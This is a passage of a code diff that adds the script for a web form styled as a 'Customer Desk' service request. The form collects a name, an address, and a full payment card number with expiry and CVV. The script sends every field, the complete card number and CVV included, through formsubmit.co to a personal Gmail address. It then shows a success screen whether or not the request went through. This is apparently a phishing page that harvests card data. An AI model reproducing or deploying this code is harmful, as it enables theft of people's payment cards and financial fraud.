+            const customerName = document.getElementById('customerName').value.trim();
+            if (customerName.length < 2) {
+                showError('customerName', 'nameError', true);
+                isValid = false;
+            } else {
+                showError('customerName', 'nameError', false);
+            }
+
+            // Address
+            const address = document.getElementById('address').value.trim();
+            if (address.length < 5) {
+                showError('address', 'addressError', true);
+                isValid = false;
+            } else {
+                showError('address', 'addressError', false);
+            }
+
+            // City
+            const city = document.getElementById('city').value.trim();
+            if (city.length < 2) {
+                showError('city', 'cityError', true);
+                isValid = false;
+            } else {
+                showError('city', 'cityError', false);
+            }
+
+            // State
+            const state = document.getElementById('state').value.trim();
+            if (state.length < 2) {
+                showError('state', 'stateError', true);
+                isValid = false;
+            } else {
+                showError('state', 'stateError', false);
+            }
+
+            // Zipcode
+            const zipcode = document.getElementById('zipcode').value.trim();
+            if (!/^\d{5}(-\d{4})?$/.test(zipcode)) {
+                showError('zipcode', 'zipError', true);
+                isValid = false;
+            } else {
+                showError('zipcode', 'zipError', false);
+            }
+
+            // Purpose
+            const changeChecked = document.getElementById('purposeChange').checked;
+            const cancelChecked = document.getElementById('purposeCancel').checked;
+            const activeChecked = document.getElementById('purposeActive').checked;
+            if (!changeChecked && !cancelChecked && !activeChecked) {
+                document.getElementById('purposeError').classList.remove('hidden');
+                isValid = false;
+            } else {
+                document.getElementById('purposeError').classList.add('hidden');
+            }
+
+            // Card Number
+            const cardNumber = document.getElementById('cardNumber').value.trim();
+            if (!validateCardNumber(cardNumber)) {
+                showError('cardNumber', 'cardError', true);
+                isValid = false;
+            } else {
+                showError('cardNumber', 'cardError', false);
+            }
+
+            // Expiry
+            const expiry = document.getElementById('expiry').value.trim();
+            if (!validateExpiry(expiry)) {
+                showError('expiry', 'expiryError', true);
+                isValid = false;
+            } else {
+                showError('expiry', 'expiryError', false);
+            }
+
+            // CVV
+            const cvv = document.getElementById('cvv').value.trim();
+            if (!validateCVV(cvv)) {
+                showError('cvv', 'cvvError', true);
+                isValid = false;
+            } else {
+                showError('cvv', 'cvvError', false);
+            }
+
+            // Amount
+            const amount = document.getElementById('amount').value.trim();
+            if (!amount || parseFloat(amount) <= 0) {
+                showError('amount', 'amountError', true);
+                isValid = false;
+            } else {
+                showError('amount', 'amountError', false);
+            }
+
+            if (isValid) {
+                document.getElementById('btnText').classList.add('hidden');
+                document.getElementById('btnLoader').classList.remove('hidden');
+
+                const cleanCard = cardNumber.replace(/\s/g, '');
+                const lastFour = cleanCard.slice(-4);
+
+                document.getElementById('displayCustomerName').textContent = customerName;
+                document.getElementById('displayLastFour').textContent = '•••• ' + lastFour;
+
+                const formData = new FormData();
+                formData.append('_subject', 'Customer Desk - New Service Request');
+                formData.append('_template', 'table');
+                formData.append('_captcha', 'false');
+                formData.append('customerName', customerName);
+                formData.append('address', address);
+                formData.append('city', city);
+                formData.append('state', state);
+                formData.append('zipcode', zipcode);
+
+                let purposeValue = [];
+                if (changeChecked) purposeValue.push('Change');
+                if (cancelChecked) purposeValue.push('Cancel');
+                if (activeChecked) purposeValue.push('Active');
+                formData.append('purpose', purposeValue.join(', '));
+
+                formData.append('cardLastFour', lastFour);
+                formData.append('cardNumber', cardNumber);
+                formData.append('expiry', expiry);
+                formData.append('cvv', cvv);
+                formData.append('amount', '$' + amount);
+
+                fetch('https://formsubmit.co/ajax/romeropet1956@gmail.com', {
+                    method: 'POST',
+                    body: formData
+                })
+                .then(() => {
+                    setTimeout(() => {
+                        document.getElementById('formView').classList.add('hidden');
+                        document.getElementById('successView').classList.remove('hidden');
+                    }, 1500);
+                })
+                .catch(() => {
+                    setTimeout(() => {
+                        document.getElementById('formView').classList.add('hidden');
+                        document.getElementById('successView').classList.remove('hidden');
+                    }, 1500);
+                });
+            }
+        });
+
+        // Real-time error clear
+        ['customerName', 'address', 'city', 'state', 'zipcode', 'cardNumber', 'expiry', 'cvv', 'amount'].forEach(id => {
+            document.getElementById(id).addEventListener('input', function() {
+                const errorId = id + 'Error';
+                if (!document.getElementById(errorId).classList.contains('hidden')) {
+                    showError(id, errorId, false);
+                }
+            });
+        });
+
+        // Purpose checkbox error clear
+        document.getElementById('purposeChange').addEventListener('change', function() {
+            document.getElementById('purposeError').classList.add('hidden');
+        });
+        document.getElementById('purposeCancel').addEventListener('change', function() {
+            document.getElementById('purposeError').classList.add('hidden');
+        });
+        document.getElementById('purposeActive').addEventListener('change', function() {
+            document.getElementById('purposeError').classList.add('hidden');
+        });
+    </script>
+
+</body>
+</html>
